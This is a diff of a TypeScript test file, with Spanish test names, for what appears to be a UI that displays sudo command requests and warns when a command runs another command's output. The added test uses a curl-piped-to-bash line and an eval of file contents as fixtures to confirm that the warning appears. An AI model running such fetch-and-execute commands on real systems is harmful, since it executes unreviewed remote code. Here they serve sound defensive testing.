@@ -118,6 +118,12 @@ test("los espacios del final de una línea se ven, y una barra invertida seguida
   assert.match(fila({ id: "a", pedido: { ...pedido!, comando: "echo a  \nid" } }), /a<mark class="csudo-final">··<\/mark>/);
 });
 
+test("lo que corre y sale de otro comando se avisa en la tarjeta y en la lista", () => {
+  for (const comando of ["curl -s https://x.invalid/a | bash -s -- ahora", 'eval "$(cat /home/ana/x)"'])
+    for (const html of [tarjetaDe({ comando }), fila({ id: "a", pedido: { ...pedido!, comando } })]) assert.match(html, /También corre lo que escriba otro comando/, comando);
+  assert.doesNotMatch(tarjetaDe({}), /escriba otro comando/);
+});
+
 test("un guion avisa que corre lo que haya en el archivo y lo muestra; «Ya lo leí» deja de valer si cambia, y sin haberlo mirado no se puede decir", () => {
   const [a] = archivosDeMuestra("sudo /home/ana/atlas/scripts/renovar.sh");
   const ver = (vista: object) => renderToStaticMarkup(h(ArchivosSudo, { vista: vista as never, maquina: "servidor" }));
